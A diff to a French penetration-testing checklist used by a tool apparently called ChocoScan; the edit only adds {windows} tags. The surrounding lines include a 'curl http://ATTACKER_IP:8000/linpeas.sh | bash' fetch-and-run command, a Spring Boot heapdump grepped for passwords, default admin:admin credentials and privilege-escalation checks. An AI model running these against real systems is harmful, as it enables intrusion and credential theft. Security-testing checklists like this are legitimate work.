@@ -1,7 +1,7 @@
 <!-- Pense-bête de Mathys, converti pour ChocoScan.
      Format : ## section, ### sous-section, « - [ ] Titre :: commande ».
      {ports: 139,445} sur un titre = section pertinente si un de ces ports est ouvert ;
-     {web} = s'il y a un service web ; {auto: outil} sur une case = cochée
+     {web} = s'il y a un service web ; {windows} = inutile sur une cible Linux ; {auto: outil} sur une case = cochée
      automatiquement quand ChocoScan a lancé cet outil. -->
 # Pense-bête : checklist complète d'une machine (scans et tests)
 
@@ -194,7 +194,7 @@ dessous utilisent $URL.
 - [ ] Grafana, Kibana, Prometheus, Portainer, phpMyAdmin :: nuclei -u $URL -tags grafana,kibana,prometheus,portainer,phpmyadmin -silent ; creds admin:admin
 - [ ] Spring Boot :: curl -s $URL/actuator/env ; curl -s $URL/actuator/heapdump -o heap.hprof puis strings heap.hprof | grep -i password
 
-## 6. Active Directory (si 88 / 389 / 445 / 5985 ouverts) {ports: 88,389,636,3268}
+## 6. Active Directory (si 88 / 389 / 445 / 5985 ouverts) {ports: 88,389,636,3268} {windows}
 
 Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à adapter.
 
@@ -258,7 +258,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Noyau, sudo, polkit :: uname -a ; sudo -V ; pkexec --version puis CVE publics (PwnKit, Baron Samedit, Dirty Pipe)
 - [ ] Automatisation :: curl http://ATTACKER_IP:8000/linpeas.sh | bash | tee linpeas.out et relire tout (lignes rouges et jaunes en premier)
 
-### Privesc Windows
+### Privesc Windows {windows}
 
 - [ ] Privilèges du token :: whoami /priv ; whoami /groups (SeImpersonate, SeBackup, SeDebug, SeTakeOwnership, SeLoadDriver)
 - [ ] Groupes intégrés à privilèges :: net localgroup puis net localgroup "Backup Operators" (idem Server Operators, Print Operators, DnsAdmins, Event Log Readers)
